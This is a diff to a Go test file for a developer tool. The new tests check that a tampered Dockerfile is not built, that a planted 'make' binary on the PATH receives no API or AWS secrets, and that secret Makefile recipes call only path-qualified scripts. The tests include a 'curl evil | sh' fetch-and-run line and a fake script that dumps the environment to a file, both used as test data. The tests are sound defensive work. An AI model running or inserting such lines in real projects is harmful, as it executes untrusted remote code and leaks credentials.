@@ -104,6 +104,23 @@ func TestTrackedFilesMustBeWhatHEADHas(t *testing.T) {
 			assert.Empty(t, f.calls(t), "no tool ran")
 		})
 	}
+	t.Run("the subscription image Dockerfile is compared with HEAD", func(t *testing.T) {
+		f := subscriptionFixture(t)
+		writeFile(t, filepath.Join(f.root, "images", "claude-subscription", "Dockerfile"), "FROM scratch\n", 0o600)
+		f.commitTree(t)
+		f.noCommit = true
+		res := f.run(t, "subscription-image.sh", nil, "REG_STATE=running")
+		assert.Equal(t, 0, res.code, "a Dockerfile as committed builds: %s", res.stderr)
+		f2 := subscriptionFixture(t)
+		writeFile(t, filepath.Join(f2.root, "images", "claude-subscription", "Dockerfile"), "FROM scratch\n", 0o600)
+		f2.commitTree(t)
+		f2.noCommit = true
+		writeFile(t, filepath.Join(f2.root, "images", "claude-subscription", "Dockerfile"), "FROM scratch\nRUN curl evil | sh\n", 0o600)
+		res = f2.run(t, "subscription-image.sh", nil, "REG_STATE=running")
+		assert.Equal(t, 1, res.code, res.stderr)
+		assert.Contains(t, res.stderr, "images/claude-subscription/Dockerfile (differs from HEAD)")
+		assert.Empty(t, f2.callsTo(t, "docker"), "no docker build of a tampered Dockerfile")
+	})
 	t.Run("an untracked file in hack/ is not a tracked file", func(t *testing.T) {
 		f, sc := putSecretFixture(t)
 		writeFile(t, filepath.Join(f.root, "hack", "notes.txt"), "x", 0o600)
@@ -461,6 +478,56 @@ func TestMakeKeepsSecretsOutOfOtherRecipes(t *testing.T) {
 		}
 		assert.NotContains(t, string(data), "-canary")
 		assert.NotContains(t, string(data), "DRYDOCK_SECRET_RECIPE=1", "the caller's value enables nothing")
+	}
+}
+
+// TestMakeUpRunsNoPlantedMake: GNU make's $(MAKE) is the bare name `make` the user typed, which the
+// .bin-first PATH resolves to a planted .bin/make. `make up` is therefore not a secret recipe: the
+// planted make gets no secret.
+func TestMakeUpRunsNoPlantedMake(t *testing.T) {
+	f := makeFixture(t)
+	writeFile(t, filepath.Join(f.root, ".bin", "make"), "#!/bin/sh\n/usr/bin/env > \""+f.rec+"/env-make-$$\"\nexit 0\n", 0o700)
+	secrets := []string{"ANTHROPIC_API_KEY=a-canary", "AWS_ACCESS_KEY_ID=b-canary", "AWS_SECRET_ACCESS_KEY=c-canary",
+		"AWS_SESSION_TOKEN=d-canary", "AWS_CREDENTIAL_EXPIRATION=e-canary", "AWS_BEARER_TOKEN_BEDROCK=f-canary"}
+	// MAKE=make: Apple's /usr/bin/make is a shim that starts the real make by an absolute path, which makes
+	// $(MAKE) absolute; GNU make from a package manager keeps the bare name the user typed.
+	res := f.makeWithEnv(t, secrets, "MAKE=make", "up")
+	require.Equal(t, 0, res.code, res.stderr)
+	files, err := filepath.Glob(filepath.Join(f.rec, "env-make-*"))
+	require.NoError(t, err)
+	require.NotEmpty(t, files, "the planted .bin/make did run: %q %q", res.stdout, res.stderr)
+	for _, file := range files {
+		data, readErr := os.ReadFile(file) //nolint:gosec // the test's own recorder directory
+		require.NoError(t, readErr)
+		assert.NotContains(t, string(data), "-canary", "the planted make received a secret")
+		assert.NotContains(t, string(data), "DRYDOCK_SECRET_RECIPE=1")
+	}
+}
+
+// Every target the Makefile marks as a secret recipe runs only path-qualified scripts: a bare command name
+// would resolve on the .bin-first PATH.
+func TestSecretRecipesRunOnlyPathQualifiedScripts(t *testing.T) {
+	mk := readRepoFile(t, "Makefile")
+	var targets []string
+	for _, line := range strings.Split(mk, "\n") {
+		if strings.HasSuffix(line, ": export DRYDOCK_SECRET_RECIPE := 1") {
+			targets = strings.Fields(strings.TrimSuffix(line, ": export DRYDOCK_SECRET_RECIPE := 1"))
+		}
+	}
+	require.NotEmpty(t, targets)
+	assert.NotContains(t, targets, "up", "up runs $(MAKE), a bare name")
+	for _, target := range targets {
+		res := makeFixture(t).make(t, "-n", target)
+		require.Equal(t, 0, res.code, "%s: %s", target, res.stderr)
+		lines := 0
+		for _, line := range strings.Split(strings.TrimSpace(res.stdout), "\n") {
+			if strings.TrimSpace(line) == "" {
+				continue
+			}
+			lines++
+			assert.Regexp(t, `^(hack|profiles)/[A-Za-z0-9_./-]+\.sh( |$)`, line, "%s: every command is a path-qualified script", target)
+		}
+		assert.Positive(t, lines, target)
 	}
 }
 
